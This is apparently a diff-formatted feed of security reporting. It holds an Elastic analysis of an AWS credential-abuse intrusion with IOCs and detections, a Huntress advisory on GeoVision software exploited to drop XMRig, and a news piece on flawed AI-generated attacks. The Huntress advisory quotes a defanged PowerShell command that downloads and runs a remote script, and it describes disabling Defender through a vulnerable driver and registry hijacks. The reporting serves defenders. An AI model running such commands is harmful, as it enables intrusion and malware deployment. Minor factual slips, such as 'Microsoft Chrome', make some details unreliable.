-Elastic Workflows, shipped with the stack (9.4+), lets detection rules invoke custom workflows with a YAML-defined pipeline of steps on every alert. As a PoC we created a custom workflow that triggered on the detections shared below while emulating this behavior that mirrors suggested response actions.
-
-On every alert, the workflow does the following, executing in seconds and aiding with containment of the identity:
-
-Triggers on AWS EC2 Bulk User Data Enumeration detection rule
-
-Iterates each user name associated with the alerts
-
-Invokes an AWS Lambda function through Elastic’s AWS Lambda connector
-
-Deactivates compromised access key using iam:UpdateAccessKey.
-
-Blocks older temporary sessions associated with IAM user by adding inline deny policy via iam:PutUserPolicy and aws:TokenIssueTime cutoff
-
-Quarantines IAM user by attaching inline deny-all policy
-
-An example of this workflow can be found here.
-
-MITRE ATT&CK techniques observed in this AWS intrusion
-
-The activity maps to five techniques across four tactics.
-
-Tactic
-
-Technique
-
-Evidence
-
-Initial Access
-
-T1078.004 Valid Accounts: Cloud Accounts
-
-IAM user and instance role credentials used from an external IP
-
-Discovery
-
-T1087.004 Account Discovery: Cloud Account
-
-GetCallerIdentity across 8 identities in 4 accounts
-
-Credential Access
-
-T1552.005 Unsecured Credentials: Cloud Instance Metadata API
-
-58 DescribeInstanceAttribute calls for user data
-
-Credential Access
-
-T1555.006 Credentials from Password Stores: Cloud Secrets Management Stores
-
-GetSecretValue and GetParameter with decryption
-
-Execution
-
-T1651 Cloud Administration Command
-
-SSM SendCommand
-
-Indicators of compromise (IOCs)
-
-Three IPs in one /24 are linked to CyberStrikeAI, and only the first appeared in our AWS telemetry. The behavioral indicators below are more durable than the IPs, because the operator can change servers.
-
-IP (defanged)
-
-Seen in AWS telemetry
-
-Notes
-
-43[.]240[.]29[.]11
-
-Yes, 78 alerts
-
-Source of all alerts. CyberStrikeAI web interface on port 8080 with a self-signed certificate
-
-43[.]240[.]29[.]28
-
-Not in this investigation
-
-CyberStrikeAI page on port 8080, with the same hosting (AS133199), FOFA fid, and TLS certificate as 43[.]240[.]29[.]11
-
-43[.]240[.]29[.]33
-
-Not in this investigation
-
-CyberStrikeAI page on port 8080, with the same hosting (AS133199), FOFA fid, and TLS certificate as 43[.]240[.]29[.]11
-
-CyberStrikeAI fingerprint. All three IPs serve the same self-signed certificate, with an identical serial number and public key:
-
-Attribute
-
-Value
-
-Type
-
-Page title
-
-CyberStrikeAI
-
-Default
-
-Service port
-
-8080
-
-Default
-
-Certificate issuer
-
-CommonName CyberStrikeAI, organization empty
-
-Default
-
-Certificate subject
-
-CommonName CyberStrikeAI, organization empty
-
-Default
-
-Certificate type
-
-Self-signed, untrusted, X.509 v3
-
-Default
-
-Signature algorithm
-
-ECDSA-SHA256
-
-Default
-
-Public key algorithm
-
-ECDSA
-
-Default
-
-Key usage
-
-Digital Signature, with extended key usage Server Auth
-
-Default
-
-Subject alternative names
-
-DNS localhost, IP 127.0.0.1 and ::1
-
-Default
-
-Serial number
-
-3356730520974368630
-
-Shared
-
-Validity
-
-2026-09-15 04:13 UTC to 2027-09-15 05:13 UTC
-
-Shared
-
-Public key
-
-See the block below
-
-Shared
-
-IP Addresses:
-
-43[.]240[.]29[.]11
-
-43[.]240[.]29[.]28
-
-43[.]240[.]29[.]33
-
-Certificate serial number (all three IPs)
-
-3356730520974368630
-
-Certificate ECDSA public key (all three IPs)
-
-45:FD:83:A2:38:2C:DD:70:2A:97:1D:E4:66:57:7D:E9:
-
-B0:EA:41:48:80:8A:B9:D1:63:95:90:C5:1E:A7:04:94:
-
-E3:21:7C:73:9F:EA:D2:29:3F:31:66:87:75:EC:BA:83:
-
-23:59:CA:4D:D9:7E:C2:9A:FC:FE:7D:28:5A:31:1C:67
-
-Behavioral indicators to hunt for in CloudTrail:
-
-A burst of DescribeInstanceAttribute calls requesting userData, many per second, from one role session.
-
-First-time GetCallerIdentity calls from the same external IP across several accounts or users within the same minute.
-
-GetSessionToken or GetSecretValue from an instance role session whose source IP is not the instance or your NAT.
-
-GetParameter with decryption followed within a minute by SSM SendCommand from the same role.
-
-We added two high-severity, low false positive ES|QL detections for the burst enumeration behavior: AWS EC2 Bulk User Data Enumeration alerts when one principal and source IP read userData from more than 20 distinct instances in 10 minutes, and AWS STS GetCallerIdentity Bulk Account Enumeration alerts when three or more distinct non-role identities call GetCallerIdentity from the same external IP and ASN in 10 minutes.
-
-How to respond if your AWS identities were exposed
-
-Assume anything an affected role could read is compromised, and work outward from the credentials.
-
-Rotate credentials for every identity that touched the indicator IP, and revoke active sessions, including those from temporary credentials.
-
-For instance roles, rotate by replacing the instance profile or the instance, since stolen role credentials expire but can be reissued while the host stays compromised.
-
-Treat all secrets in EC2 user data as exposed, and move them to the Secrets Manager or Parameter Store.
-
-Review SSM command history for the window of any unexpected SendCommand call to see what ran. Check for abuse of AWS-managed documents, AWS-RunShellScript and AWS-RunPowerShellScript or custom documents.
-
-Check non-production roles and secrets for overlap with production.
-
-Block the indicator IP at the WAF, VPC, NaCL and security group level, but rely on the behavioral detections, since the infrastructure can change and network blockage is not effective at stolen credentials to API calls prevention.
-
-Restrict ec2:DescribeInstanceAttribute for userData to the roles that need it, using IAM policy or a service control policy.
-
-Enable GuardDuty if it isn't already, and alert on credentials used from outside your expected IP ranges.
-
-Hunt for how the instance credentials were obtained, starting with exposed web applications, SSRF, code repositories and IMDS.
-
-Conclusion: What this intrusion means for alert correlation
-
-AI-assisted attacks are driven by objectives, so they generate a lot of alerts. One CyberStrikeAI server produced 78 alerts across six rules in 16 days, and 65 of them came on the first day. Every alert was medium or low severity, and each one looked routine on its own: a first-time GetCallerIdentity, a GetSessionToken, an SSM SendCommand from a rare user. Only the shared source IP showed they belonged to one intrusion.
-
-Defenders need high-signal detections to stop the damage early; low false positive behavior rules, such as the two bulk enumeration rules described above, that justify acting immediately. Medium and low severity alerts are good candidates for correlation, but only by source IP, and the correlation window needs to be flexible because AI-assisted activity is irregular. Here, 56 requests landed in 141 milliseconds, later steps came hours to days apart, and the operator returned after 14 days. A short fixed window would have split this intrusion into unrelated alerts.
-
-High-signal detections can also drive remediation. Attached to a workflow, such as those in the Elastic Workflows library, a rule like this can disrupt the attack automatically, for example by blocking the source IP, while analysts investigate.
-
-References
-
-CyberStrikeAI: https://github.com/Ed1s0nZ/CyberStrikeAI
-
-Team Cymru, Tracking CyberStrikeAI Usage: https://www.team-cymru.com/post/tracking-cyberstrikeai-usage
-
-Elastic Workflows: https://github.com/elastic/workflows
-
-About Elastic Security Labs
-
-Elastic Security Labs is the threat intelligence branch of Elastic Security dedicated to creating positive change in the threat landscape. Elastic Security Labs provides publicly available research on emerging threats with an analysis of strategic, operational, and tactical adversary objectives, then integrates that research with the built-in detection and response capabilities of Elastic Security.
-
-Follow Elastic Security Labs on Twitter @elasticseclabs and check out our research at www.elastic.co/security-labs/.
-
-### [GeoVision Camera Software Abused to Deploy XMRig Cryptominer](https://www.huntress.com/blog/geovision-camera-software-xmrig-cryptominer)
-2026-11-13 · Huntress Blog · Huntress
-
-> Figure 2: The attack chain observed by the SOC across multiple organizations What we saw On various endpoints where this software was publicly exposed, we first saw the...
-
-Acknowledgements: Special thanks to Zach Rogers, Cristian Poenaru, Harry Godridge, and Tanner Filip for their contributions to the analysis and triage associated with this investigation and this writeup.
-
-Background
-
-The Huntress SOC observed widespread malicious activity stemming from GeoVision webcam software this week, with the bulk of the attacks occurring between November 8 and November 10. GeoVision is a Taiwanese surveillance and access-control company.
-
-We have seen malicious activity across ten accounts and 13 organizations (all across various industries). All malicious activity stemmed from GeoStartupAgentService.exe; across many endpoints, the activity was run under the NT AUTHORITY\SYSTEM account. A search on Shodan for impacted endpoints' external IPs indicated publicly exposed GeoVision devices or management interfaces.
-
-Figure 1: Suspicious command stemming from GeoStartupAgentService.exe
-
-The detected activity originating from this parent process exhibited a similar attack chain and dropped files across most endpoints. Figure 2 breaks down the attack chain we observed.
-
-Figure 2: The attack chain observed by the SOC across multiple organizations
-
-What we saw
-
-On various endpoints where this software was publicly exposed, we first saw the GeoVision service spawn a command shell:
-
-cmd.exe /c powershell -c iex (new-object net.webclient).downloadstring('hxxp://45[.]32[.]117[[.]]34/a')
-
-The command then led to the launch of various PowerShell scripts both in memory and downloaded to disk (a, b, and c ) from 45.32.117[.]34. The PS1 extension will be added to these to help with readability.
-
-We observed a.ps1 being detonated in memory before searching for writable directories and checking if Microsoft Defender is active on the victim's environment. The secondary script (b.ps1) was written to disk before being detonated using WMI. This script also performed the same writable folder probe as the previous script before downloading kvckiller.sys. Closer inspection via VirusTotal reveals this to be a Windows kernel-mode driver (wsftprm.sys) that's previously been abused in Bring Your Own Vulnerable Driver (BYOVD) attacks as a way for threat actors to tamper with antivirus protections like Microsoft Defender.
-
-Figure 3: VirusTotal search for wsftprm.sys, which has been seen in the wild as kvckiller.sys
-
-At this stage of the attack, we also observed attackers configuring three IFEO Debugger hijacks, which abuse a Windows troubleshooting feature. Image File Execution Options (IFEO) lets administrators configure a "debugger" to start when a particular executable is launched. The setting is stored in the Windows Registry under a key named for that executable.
-
-This particular attack targeted Windows Defender components MsMpEng.exe (the Microsoft Defender Antivirus engine), SecurityHealthService.exe (the Windows Security service), and SecurityHealthSystray.exe (the Windows Security notification-area app).
-
-When Windows or another component tries to start one of those executables, the IFEO setting redirected the launch to systray.exe instead. This is a likely attempt to interfere with the launch of those components, as redirecting the launch to systray.exe can keep the intended security process from starting, depending on how the replacement is configured.
-
-Finally, c.ps1 was detonated in memory. This script's main purpose was to download and execute update.exe in the current directory, which was a custom Golang loader (reaching out to 156.246.94[.]183). At the time of the investigation, this IP was associated with the domain cctv-update[.]top, which was registered on November 7 at 02:40 UTC. This binary includes a BitTorrent Mainline DHT client and a PKARR resolver (Public-Key Addressable Resource Records). Together, they let it use a public key to find the server's current addresses on the DHT, allowing the operator to move infrastructure without registering a domain or losing access to it.
-
-On some endpoints, we also saw update.exe set up a scheduled task (PackageUpdater), which was configured to execute C:\WINDOWS\system32\config\systemprofile\update.exe every 15 minutes, which restarts update.exe if it stops. On some endpoints, we also saw the scheduled task PackageUpdater_Startup running at system startup with SYSTEM privileges.
-
-Finally, we observed this loader downloading XMRig (ApplyUpdate.exe), the open-source cryptominer that's been popular with threat actors in various attacks.
-
-Mitigation guidance
-
-This attack is a reminder that internet-exposed software can give attackers a foothold inside an organization. Organizations should remove unnecessary public access to GeoVision devices and management interfaces, placing them behind a VPN or restricting access to trusted IP addresses.
-
-Organizations running GeoVision should also look for signs of compromise, including unexpected command shells or PowerShell launched by GeoStartupAgentService.exe, and review the indicators listed in this advisory. If malicious activity is found, defenders should isolate impacted hosts and preserve evidence before removing files or changing configurations.
-
-Additionally, based on our static analysis of update.exe, we have identified several more detection opportunities for organizations:
-
-DNS queries to 8.8.8[.]8, 8.8.4[.]4, or 1.1.1[.]1 initiated by a process other than the system DNS client
-
-Outbound UDP DHT traffic on port 6881 or similar from a GeoVision server/process WebCamServer.exe
-
-schtasks /Create commands launched by update.exe
-
-Finally, the Huntress SOC has seen several previous incidents involving attackers targeting camera systems in order to carry out malicious activity. Organizations should treat camera management applications and software as part of the enterprise attack surface.
-
-Indicators of Compromise (IOCs)
-
-Item
-
-Description
-
-ApplyUpdate.exe
-
-XMRig miner
-
-PowerShell Files: a, b, c
-
-SHA256:
-
-b673c4d707828abedc767a2be6badef7454492e62c37e30cf3cc5a402fd3647b
-
-PowerShell scripts observed in the attacks
-
-wsftprm.sys
-
-Kvckiller.sys
-
-SHA256:
-
-ff5dbdcf6d7ae5d97b6f3ef412df0b977ba4a844c45b30ca78c0eeb2653d69a8
-
-Vulnerable driver abused in incident
-
-2.59.133[.]151
-
-WebCamServer.exe observed reaching out to this IP. Likely source of exploitation
-
-45.32.117[.]34
-
-IP that PowerShell scripts (a, b, and c ) were launched from
-
-156.246.94[.]183
-
-IP address that the custom Golang loader (update.exe) was reaching out to
-
-cctv-update[.]top
-
-The IP 156.246.94[.]183 resolved to this domain
-
-update.exe
-
-SHA256: f1235751c9e48e5732b7b183dc2bb175a19e4c6401dfd0e96b4cfdd0d8c54b4c
-
-Golang binary
-
-PackageUpdater
-
-PackageUpdater_Startup
-
-Scheduled tasks
-
-MITRE ATT&CK
-
-Tactic
-
-Technique
-
-Context
-
-Resource Development
-
-Stage Capabilities: Upload Malware (T1608.001)
-
-The threat actor hosted the PowerShell scripts a, b, and c on 45.32.117[.]34, and exploited endpoints retrieved and launched them from that server.
-
-Initial Access
-
-Exploit Public-Facing Application (T1190)
-
-The threat actor exploited publicly exposed GeoVision webcam software across nine accounts and 13 organizations. All malicious activity stemmed from GeoStartupAgentService.exe on endpoints whose external IPs Shodan tied to publicly exposed GeoVision devices or management interfaces.
-
-Execution
-
-Scheduled Task/Job: Scheduled Task (T1053.005)
-
-The PackageUpdater scheduled task executed C:\WINDOWS\system32\config\systemprofile\update.exe, the threat actor's Golang loader, every 15 minutes.
-
-Execution
-
-Command and Scripting Interpreter: PowerShell (T1059.001)
-
-The threat actor ran a PowerShell download cradle, powershell -c iex (new-object net.webclient).downloadstring('hxxp://45.32.117[.]34/a'), which launched the later scripts b and c.
-
-Execution
-
-Command and Scripting Interpreter: Windows Command Shell (T1059.003)
-
-The exploited GeoStartupAgentService.exe process spawned a command shell, on many endpoints under the NT AUTHORITY\SYSTEM account, to launch PowerShell.
-
-Persistence
-
-Scheduled Task/Job: Scheduled Task (T1053.005)
-
-On some endpoints, the threat actor's malware created the scheduled task PackageUpdater, which ran update.exe every 15 minutes, and PackageUpdater_Startup, which ran at system startup with SYSTEM privileges. Both tasks were designed to create persistence.
-
-Defense Impairment
-
-Modify Registry (T1112)
-
-The threat actor wrote three IFEO Debugger settings to the Windows Registry, under keys named for the Microsoft Defender and Windows Security executables, to redirect their launch to systray.exe.
-
-Defense Impairment
-
-Disable or Modify Tools (T1685)
-
-The threat actor's PowerShell scripts attempted to disable Microsoft Defender. They also configured IFEO Debugger hijacks that redirected launches of MsMpEng.exe, SecurityHealthService.exe and SecurityHealthSystray.exe to systray.exe, likely to keep those security components from starting.
-
-Discovery
-
-File and Directory Discovery (T1083)
-
-The threat actor's scripts a and b each searched the endpoint for writable directories before taking further action.
-
-Discovery
-
-Software Discovery: Security Software Discovery (T1518.001)
-
-The threat actor's script a checked whether Microsoft Defender was active in the victim's environment.
-
-Command and Control
-
-Ingress Tool Transfer (T1105)
-
-The threat actor's script b downloaded kvckiller.sys, a Windows kernel-mode driver that VirusTotal identifies as wsftprm.sys, and c downloaded the custom Golang loader update.exe. The loader then downloaded the XMRig cryptominer as ApplyUpdate.exe.
-
-Command and Control
-
-Dynamic Resolution (T1568)
-
-The threat actor's update.exe loader, which reached out to 156.246.94[.]183, included a BitTorrent Mainline DHT client and a PKARR resolver. Together they used a public key to find the server's current addresses on the DHT, which let the operator move infrastructure without registering a domain.
-
-Impact
-
-Resource Hijacking: Compute Hijacking (T1496.001)
-
-The threat actor deployed the XMRig cryptominer (ApplyUpdate.exe) on exploited endpoints to hijack their compute resources for cryptocurrency mining.
-
-### [Hackers' Overreliance on AI Can Result in Weaker Cyber-Attacks, Proofpoint Researcher Says](https://www.infosecurity-magazine.com/news/hackers-ai-weaker-cyber-attacks/)
-2026-11-13 · Infosecurity Magazine · Proofpoint
-
-> Even in vulnerability exploitation, where AI has been found to discover and exploit flaws rapidly, AI-generated exploits often have significant weaknesses over human-based activity
-
-For the past few years, cybercriminals have been adopting AI tools to enhance their malicious campaigns. However, one threat researcher has claimed that AI has not made any significant changes to the cyber threat landscape, and in many cases has made attacks less effective.
-
-Based on her findings and analysis of recent campaigns where AI was used by cybercriminals, Selena Larson, principal threat researcher at Proofpoint, shared during the IRISSCON 2026 conference in Dublin, Ireland, on November 11 how AI has, in many, cases has made attacks less effective.
-
-“We’ve all been told since 2023 that AI will make attackers better, faster and stronger. That they’ll have access to the same tools and resources as the best developers, security professionals and vulnerability researchers in the world, and will automatically become better at hacking. This is marketing nonsense, the data just doesn’t back up this assertion,” she noted.
-
-AI “Slop” Enters the Attack Chain
-
-While AI has enabled threat actors to increase the speed and scalability of campaigns, a number of groups have become overly reliant on these tools, leading to frequent errors – something Larson described as “AI slop.”
-
-Proofpoint has found such errors in AI generated malware. “We frequently run into malware where the code doesn’t actually work, there’s comments which want to do one thing, but the malware is doing something completely different,” Larson said.
-
-A similar scenario has occurred with phishing campaigns observed by Proofpoint over the past year. Larson highlighted the case of a threat actor tracked as TA4903, which specializes in business email compromise (BEC) and phishing campaigns.
-
-Historically, the group has impersonated US government entities to target organizations across a range of sectors, using sophisticated lures.
-
-However, Larson said that since the group started adopting AI tools in their attack chains, their lures have really gone downhill.
-
-This is because the AI generated emails often do not match up with the subjects and attachment – sometimes leaving the body of the message blank.
-
-In addition to AI-generated lures, the group now primarily creates phishing websites using AI coding tools. These vibe coded sites are often simplistic and take on a similar appearance in terms of colors and formatting, making them easier for targets to detect.
-
-Larson also pointed out that the use of AI-generated phishing messages to ensure correct region-specific grammar and spelling, can even make lures less believable.
-
-“Human beings often don’t know how to spell, they often are bad at grammar, people aren’t trying to be overly polished. So, I think that’s actually a bit of a detriment to some of these actors,” she added.
-
-Even in vulnerability exploitation, where AI has been found to discover and exploit flaws rapidly, AI-generated exploits often have significant weaknesses over human-based activity.
-
-Larson cited the example of the ‘BlueMoon’ exploit chain first observed in August 2026, which involved three Microsoft Chrome browser vulnerabilities chained together.
-
-The threat actors used large language models (LLMs) to write exploits, using information given in patch release notes. However, the AI-generated exploit itself was highly flawed, often not behaving as intended and generating significant noise, making attempts easily identifiable for defenders.
-
-No Change in Cyber Defense Priorities
-
-Larson said it is important to emphasize that AI is a productivity tool and does not automatically increase the sophistication of threat actor campaigns.
-
-“AI is only as good as its operator and this is, and it can lead to more sloppy mistakes,” she noted.
-
-As a result, cyber defense remains fundamentally the same. The biggest shift is the fact that AI is making it faster and easier for attackers to exploit vulnerabilities that cybersecurity professionals have been aware of for a long time.
-
-“Attacks are attacks and AI generally doesn’t really matter. Whatever you’re defending against, defense is going to remain the same,” Larson concluded.
 
 ### [Supply chain resilience in a semiconductor-powered world](https://www.mckinsey.com/industries/semiconductors/our-insights/supply-chain-resilience-in-a-semiconductor-powered-world)
 n/d · McKinsey Insights · McKinsey
